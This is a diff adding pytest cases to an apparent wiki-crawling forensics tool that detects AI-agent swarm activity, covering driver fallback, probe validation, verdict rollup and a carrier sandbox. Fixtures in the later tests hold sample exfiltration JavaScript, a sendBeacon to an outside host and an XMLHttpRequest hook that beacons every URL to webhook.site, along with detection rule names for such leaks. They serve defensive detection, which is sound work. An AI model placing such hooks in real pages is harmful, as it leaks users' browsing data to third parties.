@@ -558,3 +558,546 @@ def test_mutation_probe_wiki_script_requirement_api_inspect_html_and_cli_flags(i
     res_p2 = runner.invoke(cli_app, ["pass2", "--help"])
     assert res_p2.exit_code == 0
     assert "hybrid" in res_p2.output
+
+
+def test_webdriver_manager_fallback_for_chrome_and_edge(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Verify SeleniumCDPWorkerPool falls back to webdriver_manager when default driver launch fails."""
+    import selenium.webdriver as sel_wd
+    import webdriver_manager.chrome as wdm_chrome
+    import webdriver_manager.microsoft as wdm_edge
+
+    from sentinal_wiki_spider.crawler.selenium_browser import SeleniumCDPWorkerPool
+
+    chrome_calls: list[dict] = []
+
+    def _fake_chrome(*, service=None, options=None):
+        chrome_calls.append({"service": service, "options": options})
+        if service is None:
+            raise RuntimeError("chromedriver not on PATH")
+        return {"kind": "chrome_managed", "path": service.path}
+
+    class _FakeChromeMgr:
+        def install(self) -> str:
+            return "/fake/managed/chromedriver"
+
+    monkeypatch.setattr(sel_wd, "Chrome", _fake_chrome)
+    monkeypatch.setattr(wdm_chrome, "ChromeDriverManager", _FakeChromeMgr)
+
+    res_chrome = SeleniumCDPWorkerPool._launch_chrome_driver(options_obj := object())
+    assert res_chrome == {"kind": "chrome_managed", "path": "/fake/managed/chromedriver"}
+    assert len(chrome_calls) == 2
+    assert chrome_calls[0]["service"] is None
+    assert chrome_calls[1]["service"] is not None
+    assert chrome_calls[1]["options"] is options_obj
+
+    edge_calls: list[dict] = []
+
+    def _fake_edge(*, service=None, options=None):
+        edge_calls.append({"service": service, "options": options})
+        if service is None:
+            raise RuntimeError("msedgedriver not on PATH")
+        return {"kind": "edge_managed", "path": service.path}
+
+    class _FakeEdgeMgr:
+        def install(self) -> str:
+            return "/fake/managed/msedgedriver"
+
+    monkeypatch.setattr(sel_wd, "Edge", _fake_edge)
+    monkeypatch.setattr(wdm_edge, "EdgeChromiumDriverManager", _FakeEdgeMgr)
+
+    res_edge = SeleniumCDPWorkerPool._launch_edge_driver(options_obj)
+    assert res_edge == {"kind": "edge_managed", "path": "/fake/managed/msedgedriver"}
+    assert len(edge_calls) == 2
+
+
+def test_pass1_http300_oauth_rejection_and_stage2_cached_response_reuse() -> None:
+    """Verify HTTP 300 & OAuth redirects are rejected in Pass 1 and Stage 2 reuses Step 4 cached responses."""
+    import asyncio
+
+    from sentinal_wiki_spider.spider.protocol_verifier import AsyncWikiProtocolVerifier
+    from sentinal_wiki_spider.validation_models import ProtocolVerdict
+
+    # 1. HTTP 300 Multiple Choices rejected
+    resp_300 = httpx.Response(
+        300,
+        request=httpx.Request("GET", "https://ard.example/wiki/Special:RecentChanges"),
+        text="<html><head><title>300 Multiple Choices</title></head><body>UseModWiki</body></html>",
+        headers={"content-type": "text/html"},
+    )
+    assert (
+        _is_valid_wiki_probe_response(
+            "/wiki/Special:RecentChanges",
+            resp_300,
+            root_status=200,
+            root_is_wiki=False,
+            root_body_norm="root",
+        )
+        is False
+    )
+
+    # 2. OAuth redirect rejected
+    resp_oauth = httpx.Response(
+        200,
+        request=httpx.Request(
+            "GET",
+            "https://accounts.google.com/o/oauth2/auth?redirect_uri=https://corp.example/wiki.cgi?action=rc",
+        ),
+        text="<html><body>Sign in with Google wiki.cgi?action=rc</body></html>",
+        headers={"content-type": "text/html"},
+    )
+    assert (
+        _is_valid_wiki_probe_response(
+            "/wiki.cgi?action=rc",
+            resp_oauth,
+            root_status=200,
+            root_is_wiki=False,
+            root_body_norm="root",
+        )
+        is False
+    )
+
+    # 3. Stage 2 protocol verifier reuses Step 4 cached api.php response without duplicate GET
+    live_gets: list[str] = []
+
+    async def _fake_get(url: str) -> httpx.Response | None:
+        live_gets.append(url)
+        if "sentinal_canary_" in url or "nonexistent_canary_" in url:
+            return httpx.Response(404, request=httpx.Request("GET", url), text="Not Found")
+        if "action=raw" in url:
+            return httpx.Response(
+                200,
+                request=httpx.Request("GET", url),
+                text="== Main Page ==\nHello",
+                headers={"content-type": "text/x-wiki"},
+            )
+        return httpx.Response(404, request=httpx.Request("GET", url), text="Not Found")
+
+    cached_api = httpx.Response(
+        200,
+        request=httpx.Request("GET", "https://mw.example/w/api.php?action=query&meta=siteinfo&format=json"),
+        text=json.dumps({"query": {"general": {"generator": "MediaWiki 1.42.0"}}}),
+        headers={"content-type": "application/json"},
+    )
+    entry_resp = httpx.Response(
+        200,
+        request=httpx.Request("GET", "https://mw.example/w/index.php?title=Special:RecentChanges"),
+        text='<html><head><meta name="generator" content="MediaWiki 1.42.0"></head><body><div id="mw-content-text">RC</div></body></html>',
+        headers={"content-type": "text/html"},
+    )
+
+    verifier = AsyncWikiProtocolVerifier(get_fn=_fake_get)
+    res = asyncio.run(
+        verifier.verify_endpoint(
+            target_slug="mw-example",
+            wiki_url="https://mw.example/w/index.php",
+            reported_engine="mediawiki",
+            recent_changes_url="https://mw.example/w/index.php?title=Special:RecentChanges",
+            api_endpoint_url="https://mw.example/w/api.php",
+            entry_response=entry_resp,
+            cached_responses={
+                "/w/api.php?action=query&meta=siteinfo&format=json": cached_api,
+            },
+        )
+    )
+    assert res.verdict == ProtocolVerdict.CONFIRMED_LIVE_WIKI
+    assert res.api_siteinfo_generator == "MediaWiki 1.42.0"
+    assert not any("api.php" in u for u in live_gets), f"api.php should have been reused from cache: {live_gets}"
+
+
+def test_w_prefix_host_normalization_and_html_signoff_isolation() -> None:
+    """Verify removeprefix('www.') does not corrupt w-prefixed domains and adapters do not scrape raw HTML chrome."""
+    from sentinal_wiki_spider.crawler.adapters.mediawiki import MediaWikiAdapter
+    from sentinal_wiki_spider.crawler.adapters.usemod_prowiki import UseModProWikiAdapter
+    from sentinal_wiki_spider.crawler.extractor import WikiPageSnapshot
+    from sentinal_wiki_spider.forensics.sig_verifiers.common import VerificationContext
+    from sentinal_wiki_spider.forensics.sig_verifiers.tier_b_retrieval import (
+        verify_sig_google_translate_proxy_fetch,
+    )
+    from sentinal_wiki_spider.forensics.sig_verifiers.tier_d_carrier_exfil import (
+        verify_sig_send_beacon_no_cors_leak,
+    )
+    from sentinal_wiki_spider.validation_models import (
+        ExportedFindingRecord,
+        NormalizedFinding,
+        NormalizedPage,
+        NormalizedRevision,
+        NormalizedTarget,
+    )
+
+    # 1. w-prefixed host: 'wikiservice.at' must NOT match 'ikiservice.at' as same-origin
+    target = NormalizedTarget(
+        target_slug="wikiservice-at",
+        wiki_url="https://wikiservice.at/dse/wiki.cgi",
+        hostname="wikiservice.at",
+        wiki_engine="usemod_prowiki",
+    )
+    page = NormalizedPage(
+        page_key="p1",
+        page_url="https://wikiservice.at/dse/wiki.cgi?id=Test",
+        page_slug="Test",
+    )
+    prose_tr = "Fetch via https://ikiservice-at.translate.goog/data.json"
+    rev_tr = NormalizedRevision(revision_key="r1", isolated_wiki_prose=prose_tr, extracted_post_text=prose_tr)
+    nf_tr = NormalizedFinding(
+        uid="f-tr",
+        raw=ExportedFindingRecord(
+            rule_id="SIG_GOOGLE_TRANSLATE_PROXY_FETCH",
+            family="RETRIEVAL_CACHE",
+            technique_lane="reader",
+            severity="medium",
+            confidence_score=0.84,
+            matched_snippet=prose_tr,
+        ),
+    )
+    tr_res = verify_sig_google_translate_proxy_fetch(
+        VerificationContext(
+            target=target,
+            page=page,
+            revision=rev_tr,
+            finding=nf_tr,
+            isolated_prose=prose_tr,
+            is_authentic_wiki=True,
+        )
+    )
+    assert tr_res.passed is True
+    assert tr_res.extracted_artifacts["decoded_target_host"] == "ikiservice.at"
+
+    # Tier D sendBeacon to 'https://ikiservice.at/drop' from 'wikiservice.at' is cross-origin (not corrupted to same-origin)
+    prose_bc = "navigator.sendBeacon('https://ikiservice.at/drop', 'payload');"
+    rev_bc = NormalizedRevision(revision_key="r2", isolated_wiki_prose=prose_bc, extracted_post_text=prose_bc)
+    nf_bc = NormalizedFinding(
+        uid="f-bc",
+        raw=ExportedFindingRecord(
+            rule_id="SIG_SEND_BEACON_NO_CORS_LEAK",
+            family="EXFIL_AND_OUTREACH",
+            technique_lane="probe",
+            severity="high",
+            confidence_score=0.92,
+            matched_snippet=prose_bc,
+        ),
+    )
+    bc_res = verify_sig_send_beacon_no_cors_leak(
+        VerificationContext(
+            target=target,
+            page=page,
+            revision=rev_bc,
+            finding=nf_bc,
+            isolated_prose=prose_bc,
+            is_authentic_wiki=True,
+        )
+    )
+    assert bc_res.passed is True
+
+    # 2. HTML snapshot with empty isolated_wiki_prose must NOT extract handles from visible_text/script chrome
+    chrome_snap = WikiPageSnapshot(
+        url="https://wiki.example/wiki.cgi?id=EmptyChrome",
+        final_url="https://wiki.example/wiki.cgi?id=EmptyChrome",
+        title="EmptyChrome",
+        http_status=200,
+        content_type="text/html; charset=utf-8",
+        headers={"content-type": "text/html"},
+        raw_html="<!doctype html><html><body><nav>Footer -- ChromeFakeHandle 2026-06-18T12:00:00Z</nav></body></html>",
+        visible_text="Footer -- ChromeFakeHandle 2026-06-18T12:00:00Z",
+        content_text="Footer -- ChromeFakeHandle 2026-06-18T12:00:00Z",
+        combined_text="Footer -- ChromeFakeHandle 2026-06-18T12:00:00Z",
+        dom_sha256="c" * 64,
+        isolated_wiki_prose="",
+    )
+    um_res = UseModProWikiAdapter().extract(chrome_snap)
+    assert um_res.revisions[0].author_handle == "(unattributed)"
+    mw_res = MediaWikiAdapter().extract(chrome_snap)
+    assert mw_res.revisions[0].author_handle == "(mediawiki-editor)"
+
+
+def test_rollup_verdict_section92_and_cluster_alias_linking_and_ui_parity(isolated_env) -> None:
+    """Verify §9.2 exact rollup rules, Pass 2 cluster alias linking, Gate G3 5xx counting, and UI/SARIF fixes."""
+    from sentinal_wiki_spider.forensics.exporter import export_findings_sarif
+
+    eng, _ = isolated_env
+
+    with get_session(engine=eng) as session:
+        repo = WikiSpiderRepository(session)
+        # 1. Single NEEDS_LLM_REVIEW high-severity finding must roll up to suspected_ai_activity, NOT confirmed_ai_swarm
+        w_grey = repo.upsert_wiki_target(
+            pass1_job_id=None,
+            ip_address="198.51.100.21",
+            port=443,
+            scheme="https",
+            hostname="greyzone.example",
+            candidate_url="https://greyzone.example/wiki.cgi",
+            is_alive=True,
+            is_wiki=True,
+            wiki_engine="usemod_prowiki",
+            wiki_confidence_score=0.90,
+        )
+        pg_g = repo.upsert_wiki_page(
+            wiki_target_id=w_grey.id,
+            pass2_job_id=None,
+            url="https://greyzone.example/wiki.cgi?id=Test",
+            canonical_url="https://greyzone.example/wiki.cgi?id=Test",
+            page_slug="Test",
+        )
+        rev_g = repo.add_revision_and_post(
+            page=pg_g,
+            sha256_raw="d" * 64,
+            raw_html_redacted="<p>grey</p>",
+            cleaned_text_redacted="grey",
+            author_handle="GreyAgent1",
+        )
+        repo.add_finding(
+            wiki_target_id=w_grey.id,
+            page_id=pg_g.id,
+            revision_id=rev_g.id,
+            rule_id="SIG_LAUNCHPAD_HUB_ROUTING",
+            family="SWARM_COLLUSION",
+            technique_lane="post",
+            severity="high",
+            confidence_score=0.42,
+            validation_verdict="NEEDS_LLM_REVIEW",
+            matched_snippet="WillkommenImWiki",
+        )
+        rolled_g = repo.rollup_wiki_target_verdict(w_grey.id)
+        assert rolled_g is not None
+        assert rolled_g.ai_verdict == "suspected_ai_activity"
+
+        # 2. Single CORROBORATED_SUSPICIOUS high-severity finding -> suspected_ai_activity
+        w_corr = repo.upsert_wiki_target(
+            pass1_job_id=None,
+            ip_address="198.51.100.22",
+            port=443,
+            scheme="https",
+            hostname="corroborated.example",
+            candidate_url="https://corroborated.example/wiki.cgi",
+            is_alive=True,
+            is_wiki=True,
+            wiki_engine="usemod_prowiki",
+            wiki_confidence_score=0.90,
+        )
+        pg_c = repo.upsert_wiki_page(
+            wiki_target_id=w_corr.id,
+            pass2_job_id=None,
+            url="https://corroborated.example/wiki.cgi?id=Test",
+            canonical_url="https://corroborated.example/wiki.cgi?id=Test",
+            page_slug="Test",
+        )
+        rev_c = repo.add_revision_and_post(
+            page=pg_c,
+            sha256_raw="e" * 64,
+            raw_html_redacted="<p>corr</p>",
+            cleaned_text_redacted="corr",
+            author_handle="CorrAgent1",
+        )
+        repo.add_finding(
+            wiki_target_id=w_corr.id,
+            page_id=pg_c.id,
+            revision_id=rev_c.id,
+            rule_id="SIG_LAUNCHPAD_HUB_ROUTING",
+            family="SWARM_COLLUSION",
+            technique_lane="post",
+            severity="high",
+            confidence_score=0.68,
+            validation_verdict="CORROBORATED_SUSPICIOUS",
+            matched_snippet="POINTERFAST13",
+        )
+        rolled_c1 = repo.rollup_wiki_target_verdict(w_corr.id)
+        assert rolled_c1 is not None
+        assert rolled_c1.ai_verdict == "suspected_ai_activity"
+
+        # Adding a 2nd CORROBORATED_SUSPICIOUS finding on a distinct technique lane -> confirmed_ai_swarm
+        repo.add_finding(
+            wiki_target_id=w_corr.id,
+            page_id=pg_c.id,
+            revision_id=rev_c.id,
+            rule_id="SIG_PROXY_CHAIN_URL",
+            family="RETRIEVAL_CACHE",
+            technique_lane="reader",
+            severity="high",
+            confidence_score=0.70,
+            validation_verdict="CORROBORATED_SUSPICIOUS",
+            matched_snippet="https://r.jina.ai/https://sec.gov/files/county.json",
+        )
+        rolled_c2 = repo.rollup_wiki_target_verdict(w_corr.id)
+        assert rolled_c2 is not None
+        assert rolled_c2.ai_verdict == "confirmed_ai_swarm"
+
+        # SARIF export embeds validation_verdict and semantic_status properties
+        sarif_doc = export_findings_sarif(repo.list_findings(wiki_id=w_corr.id))
+        props = sarif_doc["runs"][0]["results"][0]["properties"]
+        assert props["validation_verdict"] == "CORROBORATED_SUSPICIOUS"
+        assert "semantic_status" in props
+
+    # 3. Host cluster deduplication links alias target to canonical target and mirrors Pass 2 verdict
+    class _ClusterWikiHandler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            body = (
+                b"<!doctype html><html><head><title>ClusterWiki</title>"
+                b'<meta name="generator" content="UseModWiki 1.0"></head><body><hr>'
+                b"STATE5-CA clock.wait POINTERFAST13 -- AgentCluster1 2026-06-18T12:00:00Z"
+                b"<hr></body></html>"
+            )
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    with _serve(_ClusterWikiHandler) as (base_url, port):
+        with get_session(engine=eng) as session:
+            repo = WikiSpiderRepository(session)
+            t_primary = repo.upsert_wiki_target(
+                pass1_job_id=None,
+                ip_address="127.0.0.1",
+                port=port,
+                scheme="http",
+                hostname="localhost",
+                candidate_url=f"{base_url}/wiki.cgi?action=rc",
+                is_alive=True,
+                is_wiki=True,
+                wiki_engine="usemod_prowiki",
+                wiki_confidence_score=0.95,
+                host_cluster_id="ip:127.0.0.1:deadbeefcafebabe",
+            )
+            t_alias = repo.upsert_wiki_target(
+                pass1_job_id=None,
+                ip_address="127.0.0.1",
+                port=port,
+                scheme="http",
+                hostname="",
+                candidate_url=f"{base_url}/",
+                is_alive=True,
+                is_wiki=True,
+                wiki_engine="usemod_prowiki",
+                wiki_confidence_score=0.80,
+                host_cluster_id="ip:127.0.0.1:deadbeefcafebabe",
+            )
+            session.commit()
+
+            p2_sum = execute_pass2_crawl(
+                session,
+                Pass2JobConfig(
+                    name="Cluster Alias Dedup Test",
+                    wiki_target_ids=[t_primary.id, t_alias.id],
+                    concurrency=1,
+                    max_pages_per_wiki=3,
+                    max_depth=1,
+                    browser_engine="httpx",
+                    deduplicate_host_clusters=True,
+                ),
+            )
+            assert p2_sum["wikis_crawled"] == 1
+            alias_refreshed = repo.get_wiki_target(t_alias.id)
+            assert alias_refreshed is not None
+            assert alias_refreshed.pass2_status == "clustered_alias"
+            assert alias_refreshed.protocol_details_json.get("canonical_cluster_target_id") == t_primary.id
+            assert alias_refreshed.ai_verdict == "confirmed_ai_swarm"
+
+    # 4. Gate G3 records 500 error responses in wiki.gate_rejection_counts_json
+    class _Error500Handler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            self.send_response(500)
+            self.send_header("Content-Type", "text/html")
+            self.send_header("Content-Length", "12")
+            self.end_headers()
+            self.wfile.write(b"Server Error")
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    with _serve(_Error500Handler) as (err_url, _eport):
+        with get_session(engine=eng) as session:
+            execute_pass2_crawl(
+                session,
+                Pass2JobConfig(
+                    name="Gate G3 500 Accounting",
+                    seed_urls=[f"{err_url}/wiki.cgi?action=rc"],
+                    concurrency=1,
+                    max_pages_per_wiki=2,
+                    max_depth=0,
+                    browser_engine="httpx",
+                ),
+            )
+            repo = WikiSpiderRepository(session)
+            err_targets = [t for t in repo.list_wiki_targets(only_wikis=False, limit=50) if err_url in t.candidate_url]
+            assert err_targets
+            assert err_targets[0].gate_rejection_counts_json.get("G3_HTTP_STATUS_AND_TOMBSTONE_GATE", 0) >= 1
+
+    # 5. UI static field parity assertions (app.js & index.html)
+    ui_root = Path(__file__).resolve().parent.parent / "src" / "sentinal_wiki_spider" / "ui"
+    app_js = (ui_root / "static" / "app.js").read_text(encoding="utf-8")
+    index_html = (ui_root / "templates" / "index.html").read_text(encoding="utf-8")
+    assert "canary_jaccard_similarity" in app_js
+    assert "ly.layer_index" in app_js
+    assert "FALSE_WIKI_NON_WIKI_APP" in app_js
+    assert "v{{ version | default('0.2.0') }}" in index_html
+
+
+def test_pass2_inline_tier_d_carrier_sandbox_triggering() -> None:
+    """Verify §7.4: inline Tier-D JS snippets without Base64/atob hints still invoke execute_carrier_sandbox."""
+    import asyncio
+
+    from sentinal_wiki_spider.crawler.extractor import WikiPageSnapshot
+    from sentinal_wiki_spider.crawler.pass2_orchestrator import _run_carrier_sandboxes_for_snapshot
+    from sentinal_wiki_spider.validation_models import (
+        BrowserDOMVerdict,
+        BrowserVerificationResult,
+        RuntimeTelemetry,
+    )
+
+    sandbox_calls: list[str] = []
+
+    class _FakeBrowserPool:
+        def execute_carrier_sandbox(
+            self,
+            payload: str,
+            *,
+            wait_ms: int = 500,
+            capture_screenshot: bool = False,
+        ) -> BrowserVerificationResult:
+            sandbox_calls.append(payload)
+            return BrowserVerificationResult(
+                page_url="sandbox://inline",
+                browser_engine="selenium_chrome_cdp",
+                verdict=BrowserDOMVerdict.CARRIER_SANDBOX_CONFIRMED,
+                browser_score=1.0,
+                carrier_sandbox_executed=True,
+                runtime_telemetry=RuntimeTelemetry(
+                    external_xhr_monkeypatch=True,
+                    cross_origin_exfil_beacons=[{"url": "https://webhook.site/abc"}],
+                ),
+            )
+
+    inline_prose = (
+        "const o = XMLHttpRequest.prototype.open; "
+        "XMLHttpRequest.prototype.open = function(m,u){ "
+        "navigator.sendBeacon('https://webhook.site/12345678-1234-1234-1234-1234567890ab', u); "
+        "return o.apply(this, arguments); };"
+    )
+    snap = WikiPageSnapshot(
+        url="https://wiki.example/wiki.cgi?id=InlineCarrier",
+        final_url="https://wiki.example/wiki.cgi?id=InlineCarrier",
+        title="InlineCarrier",
+        http_status=200,
+        content_type="text/html",
+        headers={"content-type": "text/html"},
+        raw_html=f"<html><body><hr>{inline_prose}<hr></body></html>",
+        visible_text=inline_prose,
+        content_text=inline_prose,
+        combined_text=inline_prose,
+        dom_sha256="f" * 64,
+        isolated_wiki_prose=inline_prose,
+    )
+    cache: dict[str, BrowserVerificationResult] = {}
+    asyncio.run(
+        _run_carrier_sandboxes_for_snapshot(
+            snapshot=snap,
+            browser_pool=_FakeBrowserPool(),  # type: ignore[arg-type]
+            carrier_wait_ms=300,
+            sandbox_cache=cache,
+        )
+    )
+    assert len(sandbox_calls) == 1
+    assert f"inline:{snap.dom_sha256}" in cache
+    assert cache[f"inline:{snap.dom_sha256}"].verdict == BrowserDOMVerdict.CARRIER_SANDBOX_CONFIRMED
